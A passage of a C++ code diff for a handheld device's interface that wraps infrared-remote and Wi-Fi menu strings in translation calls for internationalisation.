+        acts.push_back({tr("Delete remote"), view::ICON_MINUS, [&vm, id, f]() { nav(vm, id, "delremote", f); }, true});
         acts.push_back(view::favorite_context_action(vm, "tool:ir_use"));
         return acts;
     });
@@ -4859,7 +4866,7 @@ Worker ir_learn_worker() {
             log("start failed: " + session.last_error());
             return;
         }
-        status("point remote, press a button");
+        status(N_("point remote, press a button"));
         while (!cancel) {
             const auto pkt = session.poll();
             const bool raw_ok = pkt.activity && !pkt.raw_us.empty();
@@ -4885,7 +4892,7 @@ Worker ir_learn_worker() {
                     s.capture = std::move(sig);
                     s.have_capture = true;
                 }
-                status("captured");
+                status(N_("captured"));
                 session.stop();
                 return;  // natural finish -> DoneFn advances to confirm
             }
@@ -4905,7 +4912,7 @@ Screen make_ir_learn(VM& vm, AssetManager& assets, const Stage& st) {
 
     // Scan a single button; auto-advance to confirm when a signal is captured.
     if (st.name == "listen") {
-        return make_run(vm, assets, "Scan IR", ir_learn_worker(), [&vm, id](bool cancelled) {
+        return make_run(vm, assets, tr("Scan IR"), ir_learn_worker(), [&vm, id](bool cancelled) {
             bool have = false;
             {
                 auto& s = ir_learn_state();
@@ -4932,22 +4939,22 @@ Screen make_ir_learn(VM& vm, AssetManager& assets, const Stage& st) {
         if (!have) return make_ir_learn(vm, assets, Stage{});
         auto self = std::make_shared<screen::OptionsListScreen*>(nullptr);
         std::vector<MenuEntry> e;
-        e.push_back(stage_entry(vm, id, "Use this button \xE2\x86\x92 name", "namebtn"));
-        e.push_back({"Test (send it now)", [self, cap]() {
+        e.push_back(stage_entry(vm, id, tr("Use this button > name"), "namebtn"));
+        e.push_back({tr("Test (send it now)"), [self, cap]() {
                          std::vector<uint32_t> pulses;
                          uint32_t hz = 38000;
                          std::string err;
                          std::string msg;
                          if (tools::ir::encode_signal(cap, pulses, hz, err)) {
                              const auto r = platform::send_raw(pulses.data(), pulses.size(), hz);
-                             msg = r.ok ? "Sent test" : ("Send failed: " + r.error);
+                             msg = r.ok ? std::string(tr("Sent test")) : ("Send failed: " + r.error);
                          } else {
                              msg = "Cannot encode: " + err;
                          }
                          // Floating toast; stay on the confirm menu.
                          if (*self) (*self)->show_toast(msg);
                      }});
-        e.push_back({"Redo scan", [&vm, id]() {
+        e.push_back({tr("Redo scan"), [&vm, id]() {
                          auto& s = ir_learn_state();
                          {
                              std::lock_guard<std::mutex> lock(s.mu);
@@ -4955,7 +4962,7 @@ Screen make_ir_learn(VM& vm, AssetManager& assets, const Stage& st) {
                          }
                          nav(vm, id, "listen");
                      }});
-        e.push_back({"Discard", [&vm, id]() {
+        e.push_back({tr("Discard"), [&vm, id]() {
                          auto& s = ir_learn_state();
                          {
                              std::lock_guard<std::mutex> lock(s.mu);
@@ -4963,7 +4970,7 @@ Screen make_ir_learn(VM& vm, AssetManager& assets, const Stage& st) {
                          }
                          nav(vm, id, "");
                      }});
-        auto scr = std::make_unique<screen::OptionsListScreen>(vm, assets, "Captured: " + ir_signal_desc(cap),
+        auto scr = std::make_unique<screen::OptionsListScreen>(vm, assets, sfmt(tr("Captured: %s"), ir_signal_desc(cap).c_str()),
                                                               std::move(e));
         *self = scr.get();
         return scr;
@@ -4971,7 +4978,7 @@ Screen make_ir_learn(VM& vm, AssetManager& assets, const Stage& st) {
 
     // Name the captured button.
     if (st.name == "namebtn") {
-        return make_prompt(vm, assets, "Button name", "e.g. power, vol_up (no spaces)", "",
+        return make_prompt(vm, assets, tr("Button name"), tr("e.g. power, vol_up (no spaces)"), "",
                            [&vm, id](const std::string& v) { nav(vm, id, "addbtn", trim(v)); });
     }
 
@@ -4991,7 +4998,7 @@ Screen make_ir_learn(VM& vm, AssetManager& assets, const Stage& st) {
 
     // Finish: name the remote.
     if (st.name == "finish") {
-        return make_prompt(vm, assets, "Remote name", "save as <name>.ir (no spaces)", "",
+        return make_prompt(vm, assets, tr("Remote name"), tr("save as <name>.ir (no spaces)"), "",
                            [&vm, id](const std::string& v) { nav(vm, id, "save", trim(v)); });
     }
 
@@ -5003,20 +5010,20 @@ Screen make_ir_learn(VM& vm, AssetManager& assets, const Stage& st) {
             std::lock_guard<std::mutex> lock(S.mu);
             buttons = S.buttons;
         }
-        if (name.empty()) return make_info(vm, assets, "IR Learn", "Name required");
-        if (buttons.empty()) return make_info(vm, assets, "IR Learn", "No buttons to save");
+        if (name.empty()) return make_info(vm, assets, tr("IR Learn"), "Name required");
+        if (buttons.empty()) return make_info(vm, assets, tr("IR Learn"), "No buttons to save");
         const std::string path = (fs::path(tools::ir::ir_dir()) / (name + ".ir")).string();
         std::string err;
         if (!tools::ir::save_signals_file(path, buttons, err))
-            return make_info(vm, assets, "IR Learn", "Save failed: " + err);
+            return make_info(vm, assets, tr("IR Learn"), "Save failed: " + err);
         {
             std::lock_guard<std::mutex> lock(S.mu);
             S.buttons.clear();
             S.have_capture = false;
         }
-        return make_info(vm, assets, "IR Learn",
-                         sfmt("Saved %zu button%s to\n%s.ir", buttons.size(),
-                              buttons.size() == 1 ? "" : "s", name.c_str()));
+        return make_info(vm, assets, tr("IR Learn"),
+                         sfmt(trn("Saved %zu button to\n%s.ir", "Saved %zu buttons to\n%s.ir", buttons.size()),
+                              buttons.size(), name.c_str()));
     }
 
     // Default menu. A pending capture jumps straight to confirm.
@@ -5029,11 +5036,11 @@ Screen make_ir_learn(VM& vm, AssetManager& assets, const Stage& st) {
     }
     std::vector<MenuEntry> e;
     // A capture left pending (e.g. Esc'd back here) can be confirmed again.
-    if (have) e.push_back(stage_entry(vm, id, "Confirm last scan", "confirm"));
-    e.push_back(stage_entry(vm, id, n == 0 ? "Scan a button" : "Scan another button", "listen"));
+    if (have) e.push_back(stage_entry(vm, id, tr("Confirm last scan"), "confirm"));
+    e.push_back(stage_entry(vm, id, n == 0 ? tr("Scan a button") : tr("Scan another button"), "listen"));
     if (n > 0) {
-        e.push_back(stage_entry(vm, id, sfmt("Finish & save remote (%zu)", n), "finish"));
-        e.push_back({"Discard remote", [&vm, id]() {
+        e.push_back(stage_entry(vm, id, sfmt(tr("Finish & save remote (%zu)"), n), "finish"));
+        e.push_back({tr("Discard remote"), [&vm, id]() {
                          auto& s = ir_learn_state();
                          {
                              std::lock_guard<std::mutex> lock(s.mu);
@@ -5043,7 +5050,7 @@ Screen make_ir_learn(VM& vm, AssetManager& assets, const Stage& st) {
                          nav(vm, id, "");
                      }});
     }
-    return make_options(vm, assets, "IR Learn", std::move(e));
+    return make_options(vm, assets, tr("IR Learn"), std::move(e));
 }
 
 std::string ir_child_rel(const std::string& rel, const std::string& name) {
@@ -5075,7 +5082,7 @@ void ir_send_and_stay(VM& vm, ToolId id, const std::string& rel, const tools::ir
         return;
     }
     const auto r = platform::send_raw(pulses.data(), pulses.size(), hz);
-    stay.title = shorten(r.ok ? ("Sent " + signal.name) : ("Fail " + r.error), 28);
+    stay.title = shorten(r.ok ? sfmt(tr("Sent %s"), signal.name.c_str()) : ("Fail " + r.error), 28);
     nav(vm, id, "file", rel);
 }
 
@@ -5096,14 +5103,14 @@ std::string ir_picker_arg() {
 Screen make_ir_folder_picker(VM& vm, AssetManager& assets, ToolId id, const Stage& st) {
     if (st.name == "pickdir") {
         std::string root, rel;
-        if (!split_root_rel(st.arg, root, rel)) return make_info(vm, assets, "Library", "Bad path");
+        if (!split_root_rel(st.arg, root, rel)) return make_info(vm, assets, tr("IR library"), "Bad path");
         std::string err;
         const std::string dir = platform::resolve_under_root(root, rel, err);
         if (dir.empty() || !platform::path_is_under_root(root, dir)) {
-            return make_info(vm, assets, "Library", err.empty() ? "Path rejected" : err);
+            return make_info(vm, assets, tr("IR library"), err.empty() ? "Path rejected" : err);
         }
         std::error_code ec;
-        if (!fs::is_directory(dir, ec)) return make_info(vm, assets, "Library", "Not a folder");
+        if (!fs::is_directory(dir, ec)) return make_info(vm, assets, tr("IR library"), "Not a folder");
         std::vector<std::string> subs;
         for (const auto& de : fs::directory_iterator(dir, ec)) {
             if (ec) break;
@@ -5114,24 +5121,24 @@ Screen make_ir_folder_picker(VM& vm, AssetManager& assets, ToolId id, const Stag
         }
         std::sort(subs.begin(), subs.end(), [](const std::string& a, const std::string& b) { return lower(a) < lower(b); });
         std::vector<MenuEntry> e;
-        e.push_back(stage_entry(vm, id, "Use this folder", "savelib", dir));
+        e.push_back(stage_entry(vm, id, tr("Use this folder"), "savelib", dir));
         if (!rel.empty()) {
-            e.push_back(stage_entry(vm, id, "../", "pickdir", join_root_rel(root, parent_rel(rel))));
+            e.push_back(stage_entry(vm, id, i18n::ltr("../"), "pickdir", join_root_rel(root, parent_rel(rel))));
         } else {
-            e.push_back(stage_entry(vm, id, "Change root...", "pick"));
+            e.push_back(stage_entry(vm, id, tr("Change root..."), "pick"));
         }
         for (const auto& name : subs) {
             const std::string child = rel.empty() ? name : (rel + "/" + name);
-            e.push_back(stage_entry(vm, id, name + "/", "pickdir", join_root_rel(root, child)));
+            e.push_back(stage_entry(vm, id, i18n::ltr(name + "/"), "pickdir", join_root_rel(root, child)));
         }
-        return make_options(vm, assets, "Find library", std::move(e));
+        return make_options(vm, assets, tr("Find library"), std::move(e));
     }
     std::vector<MenuEntry> e;
     for (const auto& root : list_mount_roots()) {
         e.push_back(stage_entry(vm, id, root, "pickdir", root));
     }
-    if (e.empty()) e.push_back({"No folders", [&vm]() { vm.go_back(); }});
-    return make_options(vm, assets, "Find library", std::move(e));
+    if (e.empty()) e.push_back({tr("No folders"), [&vm]() { vm.go_back(); }});
+    return make_options(vm, assets, tr("Find library"), std::move(e));
 }
 
 Screen make_ir_learned(VM& vm, AssetManager& assets, ToolId id, const std::string& file) {
@@ -5148,14 +5155,14 @@ Screen make_ir_learned(VM& vm, AssetManager& assets, ToolId id, const std::strin
             for (const auto& ent : legacy)
                 e.push_back({ir_entry_label(ent), [&vm, ent]() { ir_send_entry(vm, ent); }});
         }
-        if (e.empty()) e.push_back({"(nothing learned yet)", [&vm]() { vm.go_back(); }});
-        return make_options(vm, assets, "Learned", std::move(e));
+        if (e.empty()) e.push_back({tr("(nothing learned yet)"), [&vm]() { vm.go_back(); }});
+        return make_options(vm, assets, tr("Learned remotes"), std::move(e));
     }
     // Show the buttons in one saved remote; selecting a button replays it.
     const std::string path = (fs::path(tools::ir::ir_dir()) / file).string();
     std::vector<tools::ir::Signal> signals;
     if (!tools::ir::load_signals_file(path, signals, err))
-        return make_info(vm, assets, "Learned", err.empty() ? "Cannot load" : err);
+        return make_info(vm, assets, tr("Learned remotes"), err.empty() ? "Cannot load" : err);
     std::vector<MenuEntry> e;
     for (const auto& sig : signals) {
         e.push_back({shorten(sig.name, 16) + "  " + ir_signal_desc(sig), [&vm, sig]() {
@@ -5167,10 +5174,10 @@ Screen make_ir_learned(VM& vm, AssetManager& assets, ToolId id, const std::strin
                              return;
                          }
                          const auto r = platform::send_raw(pulses.data(), pulses.size(), hz);
-                         nav_info(vm, r.ok ? ("Sent " + sig.name) : ("Send failed: " + r.error));
+                         nav_info(vm, r.ok ? sfmt(tr("Sent %s"), sig.name.c_str()) : ("Send failed: " + r.error));
                      }});
     }
-    if (signals.empty()) e.push_back({"(empty remote)", [&vm]() { vm.go_back(); }});
+    if (signals.empty()) e.push_back({tr("(empty remote)"), [&vm]() { vm.go_back(); }});
     return make_options(vm, assets, shorten(file, 24), std::move(e));
 }
 
@@ -5178,25 +5185,25 @@ Screen make_ir_library_dir(VM& vm, AssetManager& assets, ToolId id, const std::s
     std::vector<tools::ir::LibraryEntry> items;
     std::string err;
     if (!tools::ir::list_library(rel, items, err)) {
-        return make_info(vm, assets, "IR Browse", err.empty() ? "Cannot open library" : err);
+        return make_info(vm, assets, tr("IR Browse"), err.empty() ? "Cannot open library" : err);
     }
     std::vector<MenuEntry> e;
-    e.push_back(stage_entry(vm, id, "Search", "asksearch"));
+    e.push_back(stage_entry(vm, id, tr("Search"), "asksearch"));
     if (rel.empty()) {
-        e.push_back(stage_entry(vm, id, "Change library...", "pickdir", ir_picker_arg()));
-        e.push_back(stage_entry(vm, id, "Learned remotes", "learned"));
+        e.push_back(stage_entry(vm, id, tr("Change library..."), "pickdir", ir_picker_arg()));
+        e.push_back(stage_entry(vm, id, tr("Learned remotes"), "learned"));
     } else {
-        e.push_back(stage_entry(vm, id, "../", "dir", parent_rel(rel)));
+        e.push_back(stage_entry(vm, id, i18n::ltr("../"), "dir", parent_rel(rel)));
     }
     for (const auto& item : items) {
         if (item.directory) {
-            e.push_back(stage_entry(vm, id, item.name + "/", "dir", ir_child_rel(rel, item.name)));
+            e.push_back(stage_entry(vm, id, i18n::ltr(item.name + "/"), "dir", ir_child_rel(rel, item.name)));
         } else {
             e.push_back(stage_entry(vm, id, item.name, "file", ir_child_rel(rel, item.name)));
         }
     }
-    if (items.empty()) e.push_back({"No .ir files here", [&vm]() { vm.go_back(); }});
-    const std::string title = rel.empty() ? "Library" : shorten(rel, 28);
+    if (items.empty()) e.push_back({tr("No .ir files here"), [&vm]() { vm.go_back(); }});
+    const std::string title = rel.empty() ? tr("IR library") : shorten(rel, 28);
     return make_options(vm, assets, title, std::move(e));
 }
 
@@ -5214,13 +5221,13 @@ Screen make_ir_file_signals(VM& vm, AssetManager& assets, ToolId id, const std::
     }
     std::vector<MenuEntry> e;
     const bool fav = tools::ir::is_favorite(rel);
-    e.push_back(stage_entry(vm, id, fav ? "Remove Favorite" : "Set as Favorite", "fav", rel));
+    e.push_back(stage_entry(vm, id, fav ? tr("Remove Favorite") : tr("Set as Favorite"), "fav", rel));
     for (const auto& signal : signals) {
         const std::string proto = signal.protocol.empty() ? signal.type : signal.protocol;
         const std::string label = shorten(signal.name, 16) + "  " + shorten(proto, 10);
         e.push_back({label, [&vm, id, rel, signal]() { ir_send_and_stay(vm, id, rel, signal); }});
     }
-    if (signals.empty()) e.push_back({"No signals", [&vm]() { vm.go_back(); }});
+    if (signals.empty()) e.push_back({tr("No signals"), [&vm]() { vm.go_back(); }});
     return make_options(vm, assets, title, std::move(e));
 }
 
@@ -5265,13 +5272,13 @@ public:
 
 protected:
     void build() override {
-        make_header(content(), "Search");
+        make_header(content(), tr("Search"));
         const auto tok = tokens();
         const lv_font_t* font = assets().load_standard_font(12);
         if (!font) font = &lv_font_montserrat_12;
 
         status_ = lv_label_create(content());
-        lv_label_set_text(status_, "Scanning library");
+        view::set_label_text(status_, tr("Scanning library"));
         lv_obj_set_style_text_color(status_, tok.ink, 0);
         lv_obj_set_style_text_font(status_, font, 0);
         lv_label_set_long_mode(status_, LV_LABEL_LONG_CLIP);
@@ -5279,7 +5286,7 @@ protected:
         lv_obj_align(status_, LV_ALIGN_TOP_LEFT, 4, 22);
 
         auto* hint = lv_label_create(content());
-        lv_label_set_text(hint, query_.empty() ? "Type a name" : query_.c_str());
+        view::set_label_text(hint, query_.empty() ? tr("Type a name") : query_.c_str());
         lv_obj_set_style_text_color(hint, tok.ink_dim, 0);
         lv_obj_set_style_text_font(hint, font, 0);
         lv_label_set_long_mode(hint, LV_LABEL_LONG_CLIP);
@@ -5334,8 +5341,9 @@ private:
     void poll() {
         if (left_) return;
         if (status_) {
-            const std::string text = "Scanning library   " + std::to_string(scanned_.load(std::memory_order_relaxed));
-            lv_label_set_text(status_, text.c_str());
+            const std::string text =
+                sfmt("%s   %s", tr("Scanning library"), std::to_string(scanned_.load(std::memory_order_relaxed)).c_str());
+            view::set_label_text(status_, text.c_str());
         }
         bool done = false;
         {
@@ -5395,8 +5403,8 @@ Screen make_ir_search_results(VM& vm, AssetManager& assets, ToolId id) {
         ok = box.ok;
     }
     std::vector<MenuEntry> e;
-    e.push_back(stage_entry(vm, id, "Search", "asksearch"));
-    e.push_back(stage_entry(vm, id, "Library", "dir", ""));
+    e.push_back(stage_entry(vm, id, tr("Search"), "asksearch"));
+    e.push_back(stage_entry(vm, id, tr("IR library"), "dir", ""));
     if (!ok) {
         e.push_back({shorten(error.empty() ? "Search failed" : error, 36),
                      [&vm, id]() { nav(vm, id, "dir", ""); }});
@@ -5406,10 +5414,10 @@ Screen make_ir_search_results(VM& vm, AssetManager& assets, ToolId id) {
             e.push_back(stage_entry(vm, id, shorten(label, 36), "file", hit.relative));
         }
         if (hits.empty()) {
-            e.push_back({"No matching .ir files", [&vm, id]() { nav(vm, id, "dir", ""); }});
+            e.push_back({tr("No matching .ir files"), [&vm, id]() { nav(vm, id, "dir", ""); }});
         }
     }
-    const std::string title = query.empty() ? "Search" : shorten("Search " + query, 28);
+    const std::string title = query.empty() ? tr("Search") : shorten(sfmt(tr("Search: %s"), query.c_str()), 28);
     return make_options(vm, assets, title, std::move(e));
 }
 
@@ -5421,8 +5429,8 @@ bool ir_toggle_favorite(const std::string& rel, std::string& err) {
 
 Screen make_ir_search_menu(VM& vm, AssetManager& assets, ToolId id, const std::string& title) {
     std::vector<MenuEntry> e;
-    e.push_back(stage_entry(vm, id, "Find folder...", "pickdir", ir_picker_arg()));
-    e.push_back(stage_entry(vm, id, "Learned remotes", "learned"));
+    e.push_back(stage_entry(vm, id, tr("Find folder..."), "pickdir", ir_picker_arg()));
+    e.push_back(stage_entry(vm, id, tr("Learned remotes"), "learned"));
     return make_options(vm, assets, title, std::move(e));
 }
 
@@ -5432,20 +5440,20 @@ Screen make_ir_browse(VM& vm, AssetManager& assets, const Stage& st) {
     if (st.name == "savelib") {
         std::string err;
         if (!tools::ir::set_library_dir(st.arg, err)) {
-            return make_info(vm, assets, "IR library", err.empty() ? "Cannot save" : err);
+            return make_info(vm, assets, tr("IR library"), err.empty() ? "Cannot save" : err);
         }
-        if (tools::ir::library_dir().empty()) return make_info(vm, assets, "IR library", "Library cleared");
+        if (tools::ir::library_dir().empty()) return make_info(vm, assets, tr("IR library"), tr("Library cleared"));
         return make_ir_library_dir(vm, assets, id, "");
     }
     if (st.name == "asksearch") {
-        return make_prompt(vm, assets, "Search library", "part of a .ir file name", ir_search_query(),
+        return make_prompt(vm, assets, tr("Search library"), tr("part of a .ir file name"), ir_search_query(),
                            [&vm, id](const std::string& v) { nav(vm, id, "search", trim(v)); });
     }
     if (st.name == "search") return std::make_unique<IrSearchWaitScreen>(vm, assets, st.arg);
     if (st.name == "hits") return make_ir_search_results(vm, assets, id);
     if (st.name == "fav") {
         std::string err;
-        if (!ir_toggle_favorite(st.arg, err)) return make_info(vm, assets, "Favorite", err.empty() ? "Cannot save" : err);
+        if (!ir_toggle_favorite(st.arg, err)) return make_info(vm, assets, tr("Favorites"), err.empty() ? "Cannot save" : err);
         return make_ir_file_signals(vm, assets, id, st.arg);
     }
     if (st.name == "learned") return make_ir_learned(vm, assets, id, st.arg);
@@ -5455,7 +5463,7 @@ Screen make_ir_browse(VM& vm, AssetManager& assets, const Stage& st) {
     const std::string lib = tools::ir::library_dir();
     std::error_code ec;
     if (lib.empty() || !fs::is_directory(lib, ec)) {
-        return make_ir_search_menu(vm, assets, id, lib.empty() ? "Find library" : "Library missing");
+        return make_ir_search_menu(vm, assets, id, lib.empty() ? tr("Find library") : tr("Library missing"));
     }
     return make_ir_library_dir(vm, assets, id, "");
 }
@@ -5489,7 +5497,7 @@ Worker ir_test_rx_worker() {
             log("start failed: " + session.last_error());
             return;
         }
-        status("listening on RX...");
+        status(N_("listening on RX..."));
         log("point a remote at the device");
         log("Esc to stop");
         while (!cancel) {
@@ -5513,36 +5521,36 @@ Screen make_ir_config(VM& vm, AssetManager& assets, const Stage& st) {
     if (st.name == "savelib") {
         std::string err;
         if (!tools::ir::set_library_dir(st.arg, err)) {
-            return make_info(vm, assets, "IR library", err.empty() ? "Cannot save" : err);
+            return make_info(vm, assets, tr("IR library"), err.empty() ? "Cannot save" : err);
         }
         return make_ir_config(vm, assets, Stage{});
     }
     if (st.name == "learned") return make_ir_learned(vm, assets, id, st.arg);
-    if (st.name == "tx") return make_run(vm, assets, "Test emitter", ir_test_tx_worker());
-    if (st.name == "rx") return make_run(vm, assets, "Test receiver", ir_test_rx_worker());
+    if (st.name == "tx") return make_run(vm, assets, tr("Test emitter"), ir_test_tx_worker());
+    if (st.name == "rx") return make_run(vm, assets, tr("Test receiver"), ir_test_rx_worker());
     if (st.name == "hw") {
         const auto tx = platform::read_sender_info();
         const auto rx = platform::read_receiver_info();
         const std::string lib = tools::ir::library_dir();
         const bool ok = tx.present && rx.present;
         return make_info_card(
-            vm, assets, "IR hardware",
-            {{"TX pin", "GPIO12"},
-             {"RX pin", "GPIO13"},
-             {"emitter", tx.present ? (tx.name + " " + tx.path) : tx.error},
-             {"receiver", rx.present ? (rx.name + " " + rx.path) : rx.error},
-             {"library", lib.empty() ? "not set" : lib}},
-            ok ? "ready" : "check", ok ? view::StatusPillKind::Ok : view::StatusPillKind::Missing);
+            vm, assets, tr("IR hardware"),
+            {{N_("TX pin"), "GPIO12"},
+             {N_("RX pin"), "GPIO13"},
+             {N_("emitter"), tx.present ? (tx.name + " " + tx.path) : tx.error},
+             {N_("receiver"), rx.present ? (rx.name + " " + rx.path) : rx.error},
+             {N_("library"), lib.empty() ? tr("not set") : lib}},
+            ok ? N_("ready") : N_("check"), ok ? view::StatusPillKind::Ok : view::StatusPillKind::Missing);
     }
 
     const std::string lib = tools::ir::library_dir();
     std::vector<MenuEntry> e;
-    e.push_back(stage_entry(vm, id, lib.empty() ? "Choose library folder..." : ("Library: " + shorten(lib, 22)),
+    e.push_back(stage_entry(vm, id, lib.empty() ? tr("Choose library folder...") : sfmt(tr("Library: %s"), i18n::ltr(shorten(lib, 22)).c_str()),
                            "pickdir", ir_picker_arg()));
-    e.push_back(stage_entry(vm, id, "Test emitter", "tx"));
-    e.push_back(stage_entry(vm, id, "Test receiver", "rx"));
-    e.push_back(stage_entry(vm, id, "Hardware", "hw"));
-    return make_options(vm, assets, "IR Config", std::move(e));
+    e.push_back(stage_entry(vm, id, tr("Test emitter"), "tx"));
+    e.push_back(stage_entry(vm, id, tr("Test receiver"), "rx"));
+    e.push_back(stage_entry(vm, id, tr("Hardware"), "hw"));
+    return make_options(vm, assets, tr("IR Config"), std::move(e));
 }
 
 Worker ir_read_worker() {
@@ -5558,7 +5566,7 @@ Worker ir_read_worker() {
             log("start failed: " + session.last_error());
             return;
         }
-        status("listening...");
+        status(N_("listening..."));
         log("Esc to stop");
         while (!cancel) {
             const auto pkt = session.poll();
@@ -5605,24 +5613,24 @@ Screen make_ir_favorites(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::IrFavorites;
     if (st.name == "fav") {
         std::string err;
-        if (!ir_toggle_favorite(st.arg, err)) return make_info(vm, assets, "Favorite", err.empty() ? "Cannot save" : err);
+        if (!ir_toggle_favorite(st.arg, err)) return make_info(vm, assets, tr("Favorites"), err.empty() ? "Cannot save" : err);
         return make_ir_file_signals(vm, assets, id, st.arg);
     }
     if (st.name == "file") return make_ir_file_signals(vm, assets, id, st.arg);
     std::vector<tools::ir::Favorite> favs;
     std::string err;
     if (!tools::ir::load_favorites(favs, err)) {
-        return make_info(vm, assets, "Favorites", err.empty() ? "Cannot load favorites" : err);
+        return make_info(vm, assets, tr("Favorites"), err.empty() ? "Cannot load favorites" : err);
     }
     if (favs.empty()) {
-        return make_info(vm, assets, "Favorites",
-                         "No favorites yet.\nOpen a library remote and choose Set as Favorite.\nSaved in ir_favorites.json");
+        return make_info(vm, assets, tr("Favorites"),
+                         tr("No favorites yet.\nOpen a library remote and choose Set as Favorite.\nSaved in ir_favorites.json"));
     }
     std::vector<MenuEntry> e;
     for (const auto& fav : favs) {
         e.push_back(stage_entry(vm, id, shorten(fav.name, 28), "file", fav.relative));
     }
-    return make_options(vm, assets, "Favorites", std::move(e));
+    return make_options(vm, assets, tr("Favorites"), std::move(e));
 }
 
 struct WifiPskPending {
@@ -5638,7 +5646,7 @@ WifiPskPending& wifi_psk_pending() {
 
 Worker wifi_connect_psk_worker(std::string ssid, std::string psk) {
     return [ssid, psk](Cancel&, const Log& log, const Status& status) {
-        status("connecting to " + ssid);
+        status(sfmt(tr("connecting to %s"), ssid.c_str()));
         std::string err;
         if (platform::wifi_connect_psk(ssid, psk, err)) log("connected to " + ssid);
         else log("connect failed: " + err);
@@ -5647,7 +5655,7 @@ Worker wifi_connect_psk_worker(std::string ssid, std::string psk) {
 
 Worker wifi_disconnect_worker(bool radio_off) {
     return [radio_off](Cancel&, const Log& log, const Status& status) {
-        status(radio_off ? "turning radio off..." : "disconnecting...");
+        status(radio_off ? N_("turning radio off...") : N_("disconnecting..."));
         std::string err;
         const bool ok = radio_off ? platform::wifi_radio_off(err) : platform::wifi_disconnect(err);
         if (ok) log(radio_off ? "radio off" : "disconnected");
@@ -5662,7 +5670,7 @@ Screen make_wifi_monitor_adapter(VM& vm, AssetManager& assets) {
     const bool onboard = platform::monitor_iface_is_onboard(saved);
     std::vector<MenuEntry> e;
 
-    e.push_back({std::string(onboard ? "* " : "") + "Onboard Wi-Fi (scan)", [&vm]() {
+    e.push_back({std::string(onboard ? "* " : "") + tr("Onboard Wi-Fi (scan)"), [&vm]() {
                      platform::save_monitor_iface("onboard");
                      vm.go_back();
                  }});
@@ -5689,7 +5697,7 @@ Screen make_wifi_monitor_adapter(VM& vm, AssetManager& assets) {
     }
 
     if (!any_usb) {
-        e.push_back({err.empty() ? "No USB monitor stick (optional; Host switch + drivers)" : err,
+        e.push_back({err.empty() ? tr("No USB monitor stick (optional; Host switch + drivers)") : err,
                      []() {}});
     } else if (!onboard && !saved.empty()) {
         std::string valid_err;
@@ -5699,7 +5707,7 @@ Screen make_wifi_monitor_adapter(VM& vm, AssetManager& assets) {
         }
     }
 
-    return make_options(vm, assets, "Monitor adapter", std::move(e));
+    return make_options(vm, assets, tr("Monitor adapter"), std::move(e));
 }
 
 Screen make_wifi_analyzer(VM& vm, AssetManager& assets) {
@@ -5709,11 +5717,11 @@ Screen make_wifi_analyzer(VM& vm, AssetManager& assets) {
 
 Screen make_wifi_connect(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::WifiConnect;
-    if (st.name == "scan") return make_run(vm, assets, "Wi-Fi scan", wifi_scan_worker(false));
-    if (st.name == "open") return make_run(vm, assets, "Connect", wifi_connect_worker(st.arg));
+    if (st.name == "scan") return make_run(vm, assets, tr("Wi-Fi scan"), wifi_scan_worker(false));
+    if (st.name == "open") return make_run(vm, assets, tr("Connect"), wifi_connect_worker(st.arg));
     if (st.name == "psk") {
         const std::string ssid = st.arg;
-        return make_prompt(vm, assets, "Password", "PSK for " + ssid, "", [&vm, id, ssid](const std::string& v) {
+        return make_prompt(vm, assets, tr("Password"), sfmt(tr("Password for %s"), ssid.c_str()), "", [&vm, id, ssid](const std::string& v) {
             {
                 auto& p = wifi_psk_pending();
                 std::lock_guard<std::mutex> lock(p.mu);
@@ -5731,13 +5739,13 @@ Screen make_wifi_connect(VM& vm, AssetManager& assets, const Stage& st) {
             ssid = p.ssid;
             psk = p.psk;
         }
-        return make_run(vm, assets, "Connect", wifi_connect_psk_worker(std::move(ssid), std::move(psk)));
+        return make_run(vm, assets, tr("Connect"), wifi_connect_psk_worker(std::move(ssid), std::move(psk)));
     }
 
     // Live AP list in the shared unified view (same layout as Recon). Selecting a
     // row opens the context menu: Connect / Details.
     auto scr = std::make_unique<screen::WardriveScreen>(
-        vm, assets, "Wi-Fi Connect", "SSID",
+        vm, assets, tr("Wi-Fi Connect"), "SSID",
         [](Cancel& cancel, const screen::WardriveScreen::RowsFn& set_rows,
            const screen::WardriveScreen::StatusFn& status) {
             struct Seen {
@@ -5802,7 +5810,7 @@ Screen make_wifi_connect(VM& vm, AssetManager& assets, const Stage& st) {
                 std::vector<screen::WardriveRow> rows;
                 for (const Seen* s : order) rows.push_back(s->row);
                 set_rows(std::move(rows));
-                status(ever ? sfmt("%zu networks  %d scans  Enter to connect", seen.size(), scans)
+                status(ever ? sfmt(tr("%zu networks  %d scans  Enter to connect"), seen.size(), scans)
                             : (err.empty() ? "scanning..." : ("Wi-Fi: " + err)));
                 if (!sleep_cancel(cancel, 1500)) break;
             }
@@ -5822,17 +5830,18 @@ Screen make_wifi_connect(VM& vm, AssetManager& assets, const Stage& st) {
         std::vector<view::widgets::ContextAction> acts;
         if (connectable) {
             // Known secured SSIDs reuse the saved NM profile (no password prompt).
-            acts.push_back({"Connect", view::ICON_CH_WIFI, [&vm, ssid, is_open, known]() {
+            acts.push_back({tr("Connect"), view::ICON_CH_WIFI, [&vm, ssid, is_open, known]() {
                                 nav(vm, ToolId::WifiConnect, (is_open || known) ? "open" : "psk",
                                     ssid);
                             }});
             if (!is_open) {
-                acts.push_back({"Enter password…", view::ICON_MENU_PASSGEN,
+                // i18n: max 168 px at 14
+                acts.push_back({tr("Enter password…"), view::ICON_MENU_PASSGEN,
                                 [&vm, ssid]() { nav(vm, ToolId::WifiConnect, "psk", ssid); }});
             }
         }
-        acts.push_back({"Details", view::ICON_INFO, [raw]() { raw->show_details(); }});
-        acts.push_back({"Cancel", view::ICON_ARROW_BACK, []() {}});
+        acts.push_back({tr("Details"), view::ICON_INFO, [raw]() { raw->show_details(); }});
+        acts.push_back({tr("Cancel"), view::ICON_ARROW_BACK, []() {}});
         acts.push_back(view::favorite_context_action(vm, {}));
         return acts;
     });
@@ -5841,18 +5850,18 @@ Screen make_wifi_connect(VM& vm, AssetManager& assets, const Stage& st) {
 
 Screen make_wifi_disconnect(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::WifiDisconnect;
-    if (st.name == "now") return make_run(vm, assets, "Disconnect", wifi_disconnect_worker(false));
-    if (st.name == "radio") return make_run(vm, assets, "Radio off", wifi_disconnect_worker(true));
+    if (st.name == "now") return make_run(vm, assets, tr("Disconnect"), wifi_disconnect_worker(false));
+    if (st.name == "radio") return make_run(vm, assets, tr("Radio off"), wifi_disconnect_worker(true));
